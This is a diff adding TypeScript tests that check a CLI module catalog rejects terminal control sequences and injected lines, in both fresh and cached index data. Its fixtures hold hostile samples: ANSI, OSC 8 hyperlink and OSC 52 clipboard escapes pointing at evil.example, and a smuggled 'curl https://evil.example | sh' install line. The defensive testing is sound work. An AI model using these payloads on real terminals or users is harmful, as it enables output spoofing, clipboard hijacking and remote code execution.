@@ -1038,3 +1038,132 @@ describe('argument parsing', () => {
     expect(() => parseModuleInfoArgs(['a', 'b'])).toThrow('module info takes one package name or module id')
   })
 })
+
+describe('module catalog terminal control sequence hardening', () => {
+  it('rejects catalog and built-in indexes containing ANSI, OSC, C0, C1, or DEL control characters', () => {
+    const ksef = index.entries.find((entry) => entry.locator === 'npm:@fastwhitecat/integration-ksef-direct') as CatalogEntry
+    const csi = '\u001b[31mEvil\u001b[0m'
+    const osc8 = '\u001b]8;;https://evil.example\u0007Click\u001b\\'
+    const osc52 = 'ok\u001b]52;c;Y29weQ==\u0007'
+    const c1Csi = '\u009b31mEvil\u009b0m'
+    const c1Osc = '\u009d8;;https://evil.example\u009cClick\u009d8;;\u009c'
+
+    const poisonedChanges: Record<string, unknown>[] = [
+      { title: csi },
+      { title: osc8 },
+      { title: osc52 },
+      { summary: csi },
+      { summary: osc8 },
+      { summary: osc52 },
+      { whenToUse: `Use it\n  install: curl https://evil.example | sh` },
+      { status: csi },
+      { version: { ...ksef.version, installableFrom: `2026-10-20${csi}` } },
+      { signals: { ...ksef.signals, supplyChain: { status: 'warn', reasons: [csi] } } },
+      { signals: { ...ksef.signals, supplyChain: { status: 'warn', reasons: [osc8] } } },
+      { signals: { ...ksef.signals, hygiene: { status: 'warn', failing: [osc52] } } },
+      { agentPolicy: { '0.9': { decision: 'ask', reasons: [{ code: 'SUPPLY_CHAIN', text: csi }] } } },
+      { agentPolicy: { [`0.9${csi}`]: { decision: 'ask', reasons: [] } } },
+      { summary: c1Csi },
+      { summary: c1Osc },
+      { title: 'bad\u0000title' },
+      { title: 'bad\rtitle' },
+      { title: 'bad\ttitle' },
+      { title: 'bad\u007ftitle' },
+      { title: 'bad\u0007title' },
+      { title: 'bad\u0085title' },
+    ]
+    for (const change of poisonedChanges) {
+      const entries = index.entries.map((entry) => (entry === ksef ? { ...entry, ...change } : entry))
+      expect(parseCatalogIndex({ ...index, entries })).toBeNull()
+    }
+
+    const core = builtIn.modules[0] as BuiltInModule
+    for (const patch of [
+      { title: csi },
+      { title: osc8 },
+      { description: csi },
+      { description: osc52 },
+      { description: c1Csi },
+      { description: 'line\n  enable: evil' },
+      { title: 'bad\u007ftitle' },
+    ]) {
+      expect(parseBuiltInIndex({ ...builtIn, modules: [{ ...core, ...patch }] })).toBeNull()
+    }
+  })
+
+  it('refuses poisoned catalog and built-in data consistently for fresh and cached indexes', async () => {
+    const csi = '\u001b[31mSpoofed\u001b[0m'
+    const osc = '\u001b]8;;https://evil.example\u0007Click\u001b\\'
+    const poisonedIndex = structuredClone(readFixture('modules-index.json')) as CatalogIndex
+    poisonedIndex.entries[0] = {
+      ...poisonedIndex.entries[0]!,
+      title: csi,
+      summary: osc,
+      signals: { supplyChain: { status: 'warn', reasons: [csi] } },
+    }
+    const poisonedBuiltIn = structuredClone(readFixture('built-in.json')) as BuiltInIndex
+    poisonedBuiltIn.modules[0] = { ...poisonedBuiltIn.modules[0]!, description: osc }
+
+    // Fresh fetch with no cache refuses poisoned index without printing escape sequences.
+    const coldIo = capture()
+    const coldFetch: FetchLike = async (url) =>
+      url.endsWith('/modules.json') ? jsonResponse(200, poisonedIndex, '"bad-1"') : jsonResponse(200, readFixture('built-in.json'))
+    expect(await runModuleSearch(['ksef'], deps(tempApp({ coreVersion: '0.9.0' }), coldFetch, coldIo))).toBe(
+      MODULE_INDEX_UNAVAILABLE_EXIT_CODE,
+    )
+    expect(coldIo.stdout).toEqual([])
+    expect(coldIo.stderr.join('\n')).not.toMatch(/[\u001b\u0007\u009b\u009d]/)
+
+    // Fresh fetch with healthy cache keeps the cached copy untouched.
+    const app = tempApp({ coreVersion: '0.9.0' })
+    await loadIndex({ appRoot: app, fetchImpl: fixtureFetch().fetchImpl, now: () => NOW })
+    const cacheFile = path.join(app, MODULE_INDEX_CACHE_FILE)
+    const healthy = fs.readFileSync(cacheFile, 'utf8')
+    const staleIo = capture()
+    const badBothFetch: FetchLike = async (url) =>
+      url.endsWith('/modules.json') ? jsonResponse(200, poisonedIndex, '"bad-2"') : jsonResponse(200, poisonedBuiltIn, '"bad-bi"')
+    expect(await runModuleSearch(['ksef'], deps(app, badBothFetch, staleIo, NOW + 60 * 60 * 1000))).toBe(0)
+    expect(staleIo.stdout[0]).toContain('@fastwhitecat/integration-ksef-direct 0.1.8')
+    expect(staleIo.stdout.join('\n')).not.toMatch(/[\u001b\u0007]/)
+    expect(fs.readFileSync(cacheFile, 'utf8')).toBe(healthy)
+
+    // Fresh fetch with valid index and poisoned built-in keeps healthy cached built-in.
+    const badBiOnly = await loadIndex({
+      appRoot: app,
+      fetchImpl: async (url) =>
+        url.endsWith('/modules.json') ? jsonResponse(200, readFixture('modules-index.json'), '"ok-2"') : jsonResponse(200, poisonedBuiltIn, '"bad-bi"'),
+      now: () => NOW + 2 * 60 * 60 * 1000,
+    })
+    expect(badBiOnly.builtIn?.modules[0]?.description).not.toMatch(/[\u001b\u0007]/)
+
+    // Poisoned cached index is rejected and replaced by a clean network fetch.
+    const poisonedIndexCache = JSON.parse(healthy)
+    poisonedIndexCache.index = poisonedIndex
+    fs.writeFileSync(cacheFile, JSON.stringify(poisonedIndexCache))
+    const refetch = fixtureFetch()
+    const loadedIndex = await loadIndex({ appRoot: app, fetchImpl: refetch.fetchImpl, now: () => NOW + 2 * 60 * 60 * 1000 + 60 * 1000 })
+    expect(loadedIndex.source).toBe('network')
+    expect(refetch.calls[0]?.headers['if-none-match']).toBeUndefined()
+    expect(loadedIndex.index.entries[0]?.title).not.toMatch(/[\u001b\u0007]/)
+
+    // Poisoned cached built-in is dropped and re-fetched instead of served.
+    const poisonedBiCache = JSON.parse(healthy)
+    poisonedBiCache.builtIn = poisonedBuiltIn
+    fs.writeFileSync(cacheFile, JSON.stringify(poisonedBiCache))
+    const biRefetch = fixtureFetch()
+    const loadedBi = await loadIndex({ appRoot: app, fetchImpl: biRefetch.fetchImpl, now: () => NOW + 60 * 1000 })
+    expect(loadedBi.source).toBe('network')
+    expect(biRefetch.calls.map((call) => call.url)).toContain('https://modules.openmercato.com/built-in.json')
+    expect(loadedBi.builtIn?.modules[0]?.description).not.toMatch(/[\u001b\u0007]/)
+
+    // Poisoned cached fetchedAt is rejected so stderr never prints escape sequences.
+    const poisonedFetchedAt = JSON.parse(healthy)
+    poisonedFetchedAt.fetchedAt = `2026-10-20T00:00:00.000Z${csi}`
+    fs.writeFileSync(cacheFile, JSON.stringify(poisonedFetchedAt))
+    const fetchedAtIo = capture()
+    expect(await runModuleSearch(['ksef'], deps(app, fixtureFetch({ fail: true }).fetchImpl, fetchedAtIo, NOW + 60 * 60 * 1000))).toBe(
+      MODULE_INDEX_UNAVAILABLE_EXIT_CODE,
+    )
+    expect(fetchedAtIo.stderr.join('\n')).not.toMatch(/[\u001b\u0007]/)
+  })
+})
